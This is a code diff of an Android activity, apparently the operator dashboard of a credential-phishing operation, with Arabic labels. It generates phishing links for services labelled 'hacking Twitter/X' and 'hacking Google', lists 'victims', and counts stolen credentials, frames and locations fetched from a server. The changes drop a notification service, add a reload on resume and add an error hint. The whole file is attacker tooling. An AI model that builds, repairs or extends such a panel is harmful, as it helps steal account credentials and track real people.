@@ -1,15 +1,12 @@
 package com.panel.c2;
 
-import android.Manifest;
 import android.content.ClipData;
 import android.content.ClipboardManager;
 import android.content.Context;
 import android.content.Intent;
-import android.content.pm.PackageManager;
 import android.graphics.Color;
 import android.graphics.Typeface;
 import android.graphics.drawable.GradientDrawable;
-import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
@@ -21,8 +18,6 @@ import android.widget.ScrollView;
 import android.widget.TextView;
 import android.widget.Toast;
 import androidx.appcompat.app.AppCompatActivity;
-import androidx.core.app.ActivityCompat;
-import androidx.core.content.ContextCompat;
 
 import org.json.JSONArray;
 import org.json.JSONObject;
@@ -40,7 +35,6 @@ public class MainActivity extends AppCompatActivity {
     private final Handler ui = new Handler(Looper.getMainLooper());
     private LinearLayout listView;
 
-    // عدادات الإحصائيات
     private TextView statVictims, statCreds, statFrames, statLocations;
 
     @Override
@@ -54,7 +48,7 @@ public class MainActivity extends AppCompatActivity {
         root.setOrientation(LinearLayout.VERTICAL);
         root.setPadding(36, 36, 36, 36);
 
-        // ─── Header ───
+        // Header
         TextView header = new TextView(this);
         header.setText("لوحة التحكم");
         header.setTextColor(Color.WHITE);
@@ -69,10 +63,10 @@ public class MainActivity extends AppCompatActivity {
         sub.setPadding(0, 8, 0, 24);
         root.addView(sub);
 
-        // ─── الإحصائيات ───
+        // الإحصائيات
         root.addView(buildStatsRow());
 
-        // ─── أزرار الخدمات ───
+        // الأدوات
         TextView servicesTitle = new TextView(this);
         servicesTitle.setText("الأدوات");
         servicesTitle.setTextColor(Color.WHITE);
@@ -90,7 +84,7 @@ public class MainActivity extends AppCompatActivity {
         root.addView(makeServiceCard("اختراق تويتر / X", "X Login", "#FFFFFF", "twitter"));
         root.addView(makeServiceCard("اختراق جوجل", "Google Sign-in", "#4285F4", "google"));
 
-        // ─── الضحايا ───
+        // الضحايا
         TextView div = new TextView(this);
         div.setText("الضحايا");
         div.setTextColor(Color.WHITE);
@@ -114,28 +108,15 @@ public class MainActivity extends AppCompatActivity {
         scroll.addView(root);
         setContentView(scroll);
 
-        // إذن الإشعارات
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            if (ContextCompat.checkSelfPermission(this,
-                    Manifest.permission.POST_NOTIFICATIONS)
-                    != PackageManager.PERMISSION_GRANTED) {
-                ActivityCompat.requestPermissions(this,
-                        new String[]{Manifest.permission.POST_NOTIFICATIONS}, 100);
-            }
-        }
-
-        // خدمة الإشعارات
-        Intent svc = new Intent(this, NotifService.class);
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            startForegroundService(svc);
-        } else {
-            startService(svc);
-        }
-
         loadVictims();
     }
 
-    // ─── شريط الإحصائيات ───
+    @Override
+    protected void onResume() {
+        super.onResume();
+        loadVictims();
+    }
+
     private LinearLayout buildStatsRow() {
         LinearLayout row = new LinearLayout(this);
         row.setOrientation(LinearLayout.HORIZONTAL);
@@ -186,7 +167,6 @@ public class MainActivity extends AppCompatActivity {
         return num;
     }
 
-    // ─── كارت الخدمة ───
     private LinearLayout makeServiceCard(String title, String subtitle, String colorHex, String type) {
         GradientDrawable bg = new GradientDrawable();
         bg.setColor(Color.parseColor("#141417"));
@@ -224,7 +204,6 @@ public class MainActivity extends AppCompatActivity {
         return card;
     }
 
-    // ─── توليد رابط ───
     private void generateLink(LinearLayout card, String type) {
         for (int i = card.getChildCount() - 1; i >= 0; i--) {
             if ("linkrow".equals(card.getChildAt(i).getTag())) {
@@ -292,7 +271,6 @@ public class MainActivity extends AppCompatActivity {
         }).start();
     }
 
-    // ─── تحميل الضحايا + تحديث الإحصائيات ───
     private void loadVictims() {
         listView.removeAllViews();
         new Thread(() -> {
@@ -307,7 +285,7 @@ public class MainActivity extends AppCompatActivity {
                 ui.post(() -> {
                     listView.removeAllViews();
                     TextView t = new TextView(this);
-                    t.setText("تعذر الاتصال بالسيرفر");
+                    t.setText("تعذر الاتصال بالسيرفر\nتأكد من الرابط في الكود");
                     t.setTextColor(Color.parseColor("#FF4444"));
                     t.setTextSize(14);
                     t.setGravity(Gravity.CENTER);
@@ -378,7 +356,6 @@ public class MainActivity extends AppCompatActivity {
                 lp.setMargins(0, 0, 0, 20);
                 card.setLayoutParams(lp);
 
-                // شارة نوع الخدمة
                 TextView badge = new TextView(this);
                 badge.setText("النوع: " + type + "  |  ID: " + id);
                 badge.setTextColor(Color.parseColor("#0A84FF"));
